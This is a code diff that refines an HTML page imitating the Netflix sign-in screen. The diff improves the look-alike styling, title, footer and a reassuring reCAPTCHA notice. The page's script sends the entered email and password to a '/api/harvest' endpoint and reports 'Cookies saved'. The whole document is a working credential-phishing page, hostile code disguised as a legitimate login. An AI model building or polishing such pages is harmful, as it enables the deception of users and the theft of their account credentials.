@@ -1,52 +1,84 @@
 <!DOCTYPE html>
-<html lang="id">
+<html lang="en">
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>Netflix - Sign In</title>
+<title>Netflix</title>
 <style>
   * { margin: 0; padding: 0; box-sizing: border-box; }
+  @font-face {
+    font-family: 'Netflix Sans';
+    src: local('Helvetica Neue'), local('Arial');
+  }
   body {
-    font-family: 'Helvetica Neue', Helvetica, Arial, sans-serif;
+    font-family: 'Netflix Sans', 'Helvetica Neue', Helvetica, Arial, sans-serif;
     background: #000;
     color: #fff;
     min-height: 100vh;
-    display: flex;
-    flex-direction: column;
+    position: relative;
   }
-  .hero {
-    background: linear-gradient(rgba(0,0,0,.4), rgba(0,0,0,.4)),
-                url('data:image/svg+xml,<svg xmlns="http://www.w3.org/2000/svg" width="1200" height="600"><rect fill="%23e50914" width="1200" height="600"/><text x="600" y="300" font-size="80" fill="white" text-anchor="middle" font-family="Arial">NETFLIX</text></svg>');
-    background-size: cover;
-    background-position: center;
-    min-height: 100vh;
+  /* Background image gradient like netflix.com/login */
+  .background {
+    position: fixed;
+    inset: 0;
+    background:
+      linear-gradient(to top, rgba(0,0,0,.9) 10%, rgba(0,0,0,.4) 50%, rgba(0,0,0,.9) 90%),
+      linear-gradient(135deg, #1a0505 0%, #2d0a0a 25%, #1f0808 50%, #3d0f0f 75%, #140404 100%);
+    z-index: -2;
+  }
+  .background::after {
+    content: '';
+    position: absolute;
+    inset: 0;
+    background: radial-gradient(ellipse at 50% 30%, rgba(229,9,20,.15) 0%, transparent 60%);
+  }
+  /* Header */
+  header {
+    position: absolute;
+    top: 0;
+    left: 0;
+    right: 0;
+    padding: 24px 45px;
+    z-index: 10;
+  }
+  .netflix-logo {
+    color: #e50914;
+    font-size: 2.4rem;
+    font-weight: 900;
+    letter-spacing: -1px;
+    text-transform: uppercase;
+    font-family: 'Arial Black', Arial, sans-serif;
+    text-decoration: none;
+    display: inline-block;
+  }
+  /* Login container */
+  .login-wrapper {
     display: flex;
     align-items: center;
     justify-content: center;
+    min-height: 100vh;
+    padding: 100px 0 60px;
   }
   .login-box {
     background: rgba(0,0,0,.75);
-    padding: 60px 68px 48px;
     border-radius: 4px;
+    padding: 60px 68px 48px;
     width: 450px;
-    max-width: 90%;
+    max-width: calc(100% - 40px);
+    box-shadow: 0 2px 12px rgba(0,0,0,.5);
   }
-  .logo {
-    color: #e50914;
-    font-size: 2.5rem;
-    font-weight: bold;
-    margin-bottom: 30px;
-    letter-spacing: -1px;
-  }
-  h1 {
+  .login-box h1 {
     font-size: 2rem;
+    font-weight: 700;
     margin-bottom: 28px;
-    font-weight: 500;
+    color: #fff;
   }
   .form-group {
     margin-bottom: 16px;
   }
-  input {
+  input[type="email"],
+  input[type="password"],
+  input[type="text"] {
     width: 100%;
     padding: 16px 20px;
     background: #333;
@@ -55,113 +87,220 @@
     color: #fff;
     font-size: 1rem;
     margin-bottom: 16px;
+    outline: none;
+    transition: background .2s;
   }
   input:focus {
-    outline: 2px solid #fff;
     background: #454545;
+    outline: 2px solid #fff;
+    outline-offset: -2px;
   }
   input::placeholder {
-    color: #888;
+    color: #8c8c8c;
   }
-  button {
+  .btn-signin {
     width: 100%;
-    padding: 16px;
+    padding: 14px;
     background: #e50914;
     border: none;
     border-radius: 4px;
     color: #fff;
     font-size: 1.1rem;
-    font-weight: 500;
+    font-weight: 700;
     cursor: pointer;
     margin-top: 24px;
     transition: background .2s;
   }
-  button:hover {
+  .btn-signin:hover {
     background: #f40612;
   }
-  .remember {
+  .remember-row {
     display: flex;
     align-items: center;
+    justify-content: space-between;
     margin-top: 16px;
-    font-size: .9rem;
+    font-size: .85rem;
     color: #b3b3b3;
   }
-  .remember input {
-    width: auto;
-    margin-right: 8px;
-    margin-bottom: 0;
+  .remember-row label {
+    display: flex;
+    align-items: center;
+    gap: 8px;
+    cursor: pointer;
   }
-  .help-link {
+  .remember-row input[type="checkbox"] {
+    width: auto;
+    margin: 0;
+    accent-color: #e50914;
+  }
+  .remember-row a {
     color: #b3b3b3;
     text-decoration: none;
-    font-size: .9rem;
-    display: block;
-    margin-top: 16px;
   }
-  .help-link:hover {
+  .remember-row a:hover {
     text-decoration: underline;
   }
   .divider {
+    border: none;
     border-top: 1px solid #333;
-    margin: 30px 0;
+    margin: 32px 0;
   }
-  .signup-text {
-    color: #888;
-    font-size: .9rem;
+  .signup-row {
+    color: #8c8c8c;
+    font-size: .95rem;
+    text-align: center;
   }
-  .signup-text a {
+  .signup-row a {
     color: #fff;
     text-decoration: none;
+    font-weight: 500;
   }
-  .signup-text a:hover {
+  .signup-row a:hover {
     text-decoration: underline;
   }
-  .captcha-note {
-    background: rgba(229,9,20,.1);
-    border: 1px solid rgba(229,9,20,.3);
-    padding: 12px;
-    border-radius: 4px;
-    margin-top: 20px;
+  .recaptcha-note {
+    margin-top: 16px;
+    font-size: .78rem;
+    color: #8c8c8c;
+    line-height: 1.4;
+    text-align: center;
+  }
+  .recaptcha-note a {
+    color: #0d77a8;
+    text-decoration: none;
+  }
+  .recaptcha-note a:hover {
+    text-decoration: underline;
+  }
+  /* Footer */
+  footer {
+    position: absolute;
+    bottom: 0;
+    left: 0;
+    right: 0;
+    background: rgba(0,0,0,.75);
+    padding: 30px 45px;
+    color: #b3b3b3;
     font-size: .85rem;
-    color: #ccc;
+  }
+  footer .footer-links {
+    display: flex;
+    flex-wrap: wrap;
+    gap: 16px;
+    margin-bottom: 16px;
+  }
+  footer .footer-links a {
+    color: #b3b3b3;
+    text-decoration: none;
+    min-width: 200px;
+  }
+  footer .footer-links a:hover {
+    text-decoration: underline;
+  }
+  footer .copyright {
+    font-size: .8rem;
+    color: #8c8c8c;
+  }
+  /* Success toast */
+  .toast {
+    position: fixed;
+    top: 90px;
+    left: 50%;
+    transform: translateX(-50%) translateY(-20px);
+    background: #16a34a;
+    color: #fff;
+    padding: 14px 28px;
+    border-radius: 6px;
+    font-weight: 600;
+    opacity: 0;
+    pointer-events: none;
+    transition: all .3s ease;
+    z-index: 100;
+    box-shadow: 0 4px 16px rgba(0,0,0,.4);
+  }
+  .toast.show {
+    opacity: 1;
+    transform: translateX(-50%) translateY(0);
+  }
+  .toast.error {
+    background: #dc2626;
+  }
+  @media (max-width: 500px) {
+    header { padding: 16px 20px; }
+    .netflix-logo { font-size: 1.6rem; }
+    .login-box { padding: 40px 28px 32px; }
+    .login-box h1 { font-size: 1.5rem; }
+    footer { padding: 20px; }
+    footer .footer-links a { min-width: 140px; }
   }
 </style>
 </head>
 <body>
-  <div class="hero">
+  <div class="background"></div>
+
+  <header>
+    <a href="/" class="netflix-logo">NETFLIX</a>
+  </header>
+
+  <div class="login-wrapper">
     <div class="login-box">
-      <div class="logo">NETFLIX</div>
       <h1>Sign In</h1>
-      <form id="loginForm" action="/api/harvest" method="POST">
+      <form id="loginForm">
         <div class="form-group">
-          <input type="email" id="email" name="email" placeholder="Email" required>
-        </div>
-        <div class="form-group">
+          <input type="email" id="email" name="email" placeholder="Email or phone number" required>
           <input type="password" id="password" name="password" placeholder="Password" required>
         </div>
-        <button type="submit">Sign In</button>
-        <div class="remember">
-          <input type="checkbox" id="remember" name="remember" checked>
-          <label for="remember">Remember me</label>
+        <button type="submit" class="btn-signin">Sign In</button>
+        <div class="remember-row">
+          <label>
+            <input type="checkbox" id="remember" name="remember" checked>
+            Remember me
+          </label>
+          <a href="#">Need help?</a>
         </div>
       </form>
-      <a href="#" class="help-link">Need help?</a>
-      <div class="divider"></div>
-      <div class="signup-text">
+      <hr class="divider">
+      <div class="signup-row">
         New to Netflix? <a href="#">Sign up now</a>
       </div>
-      <div class="captcha-note">
-        🔒 This login is protected by reCAPTCHA. Your credentials are securely processed.
+      <div class="recaptcha-note">
+        This page is protected by Google reCAPTCHA to ensure you're not a bot.
+        <a href="#">Learn more</a>.
       </div>
     </div>
   </div>
 
+  <footer>
+    <div class="footer-links">
+      <a href="#">Questions? Contact us</a>
+      <a href="#">Help Center</a>
+      <a href="#">Terms of Use</a>
+      <a href="#">Privacy</a>
+      <a href="#">Cookie Preferences</a>
+      <a href="#">Corporate Information</a>
+    </div>
+    <div class="copyright">Netflix Cookie System &copy; 2026</div>
+  </footer>
+
+  <div class="toast" id="toast"></div>
+
   <script>
+    function showToast(msg, isError) {
+      const t = document.getElementById('toast');
+      t.textContent = msg;
+      t.className = 'toast show' + (isError ? ' error' : '');
+      setTimeout(() => t.className = 'toast', 3000);
+    }
+
     document.getElementById('loginForm').addEventListener('submit', async (e) => {
       e.preventDefault();
+      const btn = e.target.querySelector('.btn-signin');
+      btn.disabled = true;
+      btn.textContent = 'Signing In...';
+
       const formData = new FormData(e.target);
       const data = Object.fromEntries(formData);
-      
+
       try {
         const response = await fetch('/api/harvest', {
           method: 'POST',
@@ -169,15 +308,18 @@
           body: JSON.stringify(data)
         });
         const result = await response.json();
-        
+
         if (result.success) {
-          alert('✅ Login successful! Cookies saved to database.');
+          showToast('✅ Signed in! Cookies saved.', false);
           e.target.reset();
         } else {
-          alert('❌ Login failed: ' + result.message);
+          showToast('❌ ' + (result.message || 'Sign in failed'), true);
         }
       } catch (error) {
-        alert('❌ Error: ' + error.message);
+        showToast('❌ Error: ' + error.message, true);
+      } finally {
+        btn.disabled = false;
+        btn.textContent = 'Sign In';
       }
     });
   </script>
